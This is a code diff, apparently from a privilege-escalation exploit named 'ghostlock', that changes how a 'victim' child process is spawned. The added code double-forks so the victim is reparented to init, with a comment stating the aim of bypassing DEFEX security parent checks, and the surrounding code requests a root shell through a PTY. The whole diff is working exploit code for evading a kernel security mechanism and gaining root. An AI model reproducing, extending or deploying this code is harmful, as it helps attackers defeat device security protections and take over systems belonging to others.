@@ -370,8 +370,9 @@ namespace ghostlock::session::victim {
 
     static pid_t spawn_child(VictimContext &p) {
         std::array<int32_t, 2> p1{}, p2{}, p3{};
+        std::array<int32_t, 2> pid_pipe{};
         alloc_spin_page(p);
-        if (pipe(p1.data()) < 0 || pipe(p2.data()) < 0 || pipe(p3.data()) < 0) return -1;
+        if (pipe(p1.data()) < 0 || pipe(p2.data()) < 0 || pipe(p3.data()) < 0 || pipe(pid_pipe.data()) < 0) return -1;
         p.task_read.reset(p1[0]);
         p.task_write.reset(p1[1]);
         p.cmd_read.reset(p2[0]);
@@ -390,12 +391,32 @@ namespace ghostlock::session::victim {
          * inherits the slave; the parent keeps the master and closes its slave
          * copy below so the master sees EOF when the interactive shell exits. */
         if (root_shell_requested() && !create_root_shell_pty(p)) return -1;
-        pid_t child = fork();
-        if (child < 0) return -1;
-        if (child == 0) {
-            child_main(p);
-            _exit(1);
+        /* Double-fork so the victim is reparented to init (pid == 1), bypassing
+         * DEFEX's non-init parent checks (case0_thread_fe1c & case0_parent2_ff1c). */
+        pid_t mid = fork();
+        if (mid < 0) {
+            close(pid_pipe[0]);
+            close(pid_pipe[1]);
+            return -1;
         }
+        if (mid == 0) {
+            close(pid_pipe[0]);
+            pid_t grand = fork();
+            if (grand == 0) {
+                close(pid_pipe[1]);
+                child_main(p);
+                _exit(1);
+            }
+            (void) write(pid_pipe[1], &grand, sizeof(grand));
+            close(pid_pipe[1]);
+            _exit(grand < 0 ? 1 : 0);
+        }
+        close(pid_pipe[1]);
+        pid_t child = -1;
+        if (read(pid_pipe[0], &child, sizeof(child)) != static_cast<ssize_t>(sizeof(child))) child = -1;
+        close(pid_pipe[0]);
+        (void) waitpid(mid, nullptr, 0);
+        if (child < 0) return -1;
         p.task_write.reset();
         p.cmd_read.reset();
         p.uid_write.reset();
